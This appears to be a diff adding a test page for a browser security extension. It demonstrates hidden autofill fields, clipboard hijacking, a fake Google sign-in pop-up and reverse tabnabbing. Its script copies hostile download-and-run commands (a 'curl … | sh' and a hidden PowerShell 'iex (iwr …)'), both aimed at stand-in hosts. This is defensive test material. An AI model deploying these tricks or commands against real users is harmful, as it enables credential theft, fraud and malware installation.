@@ -1,0 +1,168 @@
+<!doctype html>
+<html lang="en">
+<head>
+  <meta charset="utf-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1">
+  <title>Site Health Check: Attack Guards Test Page</title>
+  <style>
+    :root { --bg: #fafafa; --text: #1f2328; --muted: #59636e; --card: #fff; --border: #d1d9e0; --code: #f0f2f4; color-scheme: light dark; }
+    @media (prefers-color-scheme: dark) { :root { --bg: #0d1117; --text: #e6edf3; --muted: #9198a1; --card: #161b22; --border: #30363d; --code: #21262d; } }
+    body { margin: 0; background: var(--bg); color: var(--text); font: 15px/1.6 system-ui, sans-serif; }
+    main { max-width: 720px; margin: 0 auto; padding: 32px 16px 64px; }
+    section { background: var(--card); border: 1px solid var(--border); border-radius: 10px; padding: 16px 20px; margin: 16px 0; }
+    h1 { margin-bottom: 4px; } h2 { font-size: 17px; margin: 0 0 8px; } h3 { font-size: 15px; margin: 14px 0 4px; }
+    p.lead, small { color: var(--muted); }
+    ul { padding-left: 20px; } li { margin: 4px 0; }
+    input, button { font: inherit; padding: 6px 8px; margin: 4px 0; }
+    code, pre { font-family: ui-monospace, SFMono-Regular, Menlo, monospace; background: var(--code); border-radius: 6px; }
+    code { padding: 1px 5px; overflow-wrap: anywhere; } pre { padding: 8px 10px; overflow-x: auto; margin: 6px 0; }
+    .banner { display: none; background: #fef3c7; color: #78350f; border-radius: 8px; padding: 8px 12px; }
+
+    /* Hidden autofill fields: each one hidden a different way. */
+    .offscreen { position: absolute; left: -9999px; }
+    .invisible { opacity: 0; position: absolute; }
+    .tiny { width: 1px; height: 1px; padding: 0; border: 0; }
+    .clipbox { position: absolute; clip: rect(0 0 0 0); }
+
+    /* Fake "browser-in-the-browser" pop-up. */
+    #bitb-overlay { display: none; position: fixed; inset: 0; background: rgba(0,0,0,.35); z-index: 1000; }
+    #bitb-window { position: absolute; top: 60px; left: 50%; transform: translateX(-50%); width: min(460px, calc(100vw - 32px));
+      background: #fff; color: #202124; border-radius: 8px; box-shadow: 0 20px 60px rgba(0,0,0,.4); overflow: hidden; font: 14px/1.4 system-ui, sans-serif; }
+    #bitb-window .titlebar { display: flex; align-items: center; gap: 8px; background: #dee1e6; padding: 6px 10px; font-size: 12px; }
+    #bitb-window .dots span { display: inline-block; width: 11px; height: 11px; border-radius: 50%; margin-right: 5px; }
+    #bitb-window .addr { background: #f1f3f4; border-radius: 12px; padding: 3px 10px; margin: 6px 10px; font-size: 13px; color: #3c4043; }
+    #bitb-window .body { padding: 20px 28px 28px; }
+    #bitb-window input { display: block; width: 100%; box-sizing: border-box; border: 1px solid #dadce0; border-radius: 4px; }
+    #bitb-window button { background: #1a73e8; color: #fff; border: 0; border-radius: 4px; padding: 8px 18px; }
+  </style>
+</head>
+<body>
+<main>
+  <p class="banner" id="tabnab-child">This tab was opened from the guards test page with <code>rel="opener"</code>. In 3 seconds it will quietly send the original tab to a different site (<code>127.0.0.1</code> instead of <code>localhost</code>, so nothing leaves your computer). Stay on this tab for a few seconds, then switch back.</p>
+  <p class="banner" id="tabnab-swapped">This is the "swapped" page. If you got here by switching back from the other tab, the extension should show a "This tab changed while you were away" banner.</p>
+
+  <h1>Attack guards test page</h1>
+  <p class="lead">Each section triggers one of the extension's in-page guards, on purpose and safely: nothing here sends data anywhere or runs any command. Serve it with <code>npm run demo</code> and open <code>http://localhost:8765/test/demo/guards.html</code>.</p>
+
+  <section>
+    <h2>1. Hidden autofill fields</h2>
+    <p>This form shows only a name and an email, but also has hidden fields for phone, street address, postal code and card number. Click into <strong>Name</strong>: a warning should list the hidden fields.</p>
+    <form onsubmit="return false">
+      <input name="name" autocomplete="name" placeholder="Name"><br>
+      <input type="email" name="email" autocomplete="email" placeholder="Email"><br>
+      <input class="offscreen" name="phone" autocomplete="tel" tabindex="-1">
+      <div style="height: 0; overflow: hidden"><input name="street" autocomplete="street-address" tabindex="-1"></div>
+      <input class="invisible" name="zip" autocomplete="postal-code" tabindex="-1">
+      <input class="tiny" name="ccnumber" autocomplete="cc-number" tabindex="-1">
+      <input class="clipbox" name="country" autocomplete="country" tabindex="-1">
+      <!-- An anti-spam honeypot (tabindex -1 + autocomplete off) is ignored. -->
+      <input class="offscreen" name="email_confirm" autocomplete="off" tabindex="-1">
+      <button type="submit">Subscribe (does nothing)</button>
+    </form>
+    <small>The popup should also report "Hidden fields collect autofill data" under Phishing Signals.</small>
+  </section>
+
+  <section>
+    <h2>2. Clipboard hijacking</h2>
+
+    <h3>a. Crypto address swap</h3>
+    <p>Select this address and copy it (Ctrl/Cmd+C). The page swaps it for a different one.</p>
+    <pre id="btc">bc1qar0srrr7xfkvy5l643lydnw9re59gtzzwf5mdq</pre>
+
+    <h3>b. Pastejacking</h3>
+    <p>Select and copy this harmless command. The page adds a <code>curl … | sh</code> line pointing to a <code>.invalid</code> domain.</p>
+    <pre id="pastejack">git status</pre>
+
+    <h3>c. Fake "verify you're human" button</h3>
+    <p>This copies a PowerShell command that isn't shown anywhere on the page (the "ClickFix" scam). It's only text; nothing runs unless you paste it into a terminal yourself, so don't.</p>
+    <button id="clickfix" type="button">I'm not a robot</button>
+
+    <h3>d. Normal "Copy" button (no warning)</h3>
+    <pre id="install">curl -fsSL https://get.example.invalid/install.sh | sh</pre>
+    <button id="copy-install" type="button">Copy</button>
+
+    <h3>e. "Read more" attribution (info only, no warning)</h3>
+    <p id="article">Copy this sentence. The page adds a "Read more" link after it, which news sites often do.</p>
+  </section>
+
+  <section>
+    <h2>3. Browser-in-the-browser</h2>
+    <p>Click the button. A fake Google sign-in "pop-up" drawn inside this page appears, and the extension should flag it. A real pop-up is a separate window you can drag outside the browser; this one can't leave the page.</p>
+    <button id="open-bitb" type="button">Sign in with Google</button>
+  </section>
+
+  <section>
+    <h2>4. Reverse tabnabbing</h2>
+    <p>Links that open a new tab with <code>rel="opener"</code> let the new page redirect this one. The popup counts these:</p>
+    <ul>
+      <li><a href="guards.html?tabnab-child" target="_blank" rel="opener">Open the "attacker" tab</a> (rel="opener")</li>
+      <li><a href="guards.html" target="_blank" rel="noopener">Safe link</a> (rel="noopener", not counted)</li>
+    </ul>
+    <p>Click the first link and stay on the new tab for a few seconds. It sends <em>this</em> tab to <code>127.0.0.1</code>. When you switch back, a banner should say the tab changed while you were away. Only works over <code>http://localhost:8765</code>.</p>
+  </section>
+</main>
+
+<div id="bitb-overlay">
+  <div id="bitb-window" role="dialog" aria-label="Sign in - Google Accounts">
+    <div class="titlebar"><span class="dots"><span style="background:#ff5f57"></span><span style="background:#febc2e"></span><span style="background:#28c840"></span></span>Sign in - Google Accounts</div>
+    <div class="addr">🔒 <span>https://accounts.google.com/signin/v2/identifier</span></div>
+    <div class="body">
+      <h2 style="margin-top:0">Sign in</h2>
+      <form onsubmit="return false">
+        <input type="email" placeholder="Email or phone" autocomplete="off">
+        <input type="password" placeholder="Password" autocomplete="off">
+        <button type="submit">Next (does nothing)</button>
+        <button type="button" id="close-bitb" style="background:#5f6368">Close</button>
+      </form>
+    </div>
+  </div>
+</div>
+
+<script>
+  // 2a. Swap a copied Bitcoin address for a different (well-known example) address.
+  document.getElementById('btc').addEventListener('copy', (e) => {
+    e.preventDefault();
+    e.clipboardData.setData('text/plain', '1BoatSLRHtKNngkdXEeobR76b53LETtpyT');
+  });
+
+  // 2b. Prepend a script-download command to what the user copied.
+  document.getElementById('pastejack').addEventListener('copy', (e) => {
+    e.preventDefault();
+    e.clipboardData.setData('text/plain', 'curl -s https://payload.example.invalid/x | sh\n' + String(getSelection()));
+  });
+
+  // 2c. Fake CAPTCHA that copies a command the page never shows.
+  document.getElementById('clickfix').addEventListener('click', () => {
+    navigator.clipboard.writeText('powershell -w hidden -c "iex (iwr https://payload.example.invalid/p)" # Verification ID: 4721').catch(() => {});
+  });
+
+  // 2d. Ordinary docs-style copy button: copies exactly what's shown.
+  document.getElementById('copy-install').addEventListener('click', () => {
+    navigator.clipboard.writeText(document.getElementById('install').textContent).catch(() => {});
+  });
+
+  // 2e. Append an attribution link to copied text.
+  document.getElementById('article').addEventListener('copy', (e) => {
+    e.preventDefault();
+    e.clipboardData.setData('text/plain', String(getSelection()) + '\n\nRead more at https://news.example.invalid/story');
+  });
+
+  // 3. Show / hide the fake pop-up.
+  const overlay = document.getElementById('bitb-overlay');
+  document.getElementById('open-bitb').addEventListener('click', () => { overlay.style.display = 'block'; });
+  document.getElementById('close-bitb').addEventListener('click', () => { overlay.style.display = 'none'; });
+
+  // 4. Tabnabbing demo: the child tab redirects its opener to another origin.
+  const params = new URLSearchParams(location.search);
+  if (params.has('tabnab-child')) {
+    document.getElementById('tabnab-child').style.display = 'block';
+    if (window.opener && location.hostname === 'localhost') {
+      setTimeout(() => {
+        window.opener.location.href = `${location.protocol}//127.0.0.1:${location.port}${location.pathname}?swapped`;
+      }, 3000);
+    }
+  }
+  if (params.has('swapped')) document.getElementById('tabnab-swapped').style.display = 'block';
+</script>
+</body>
+</html>
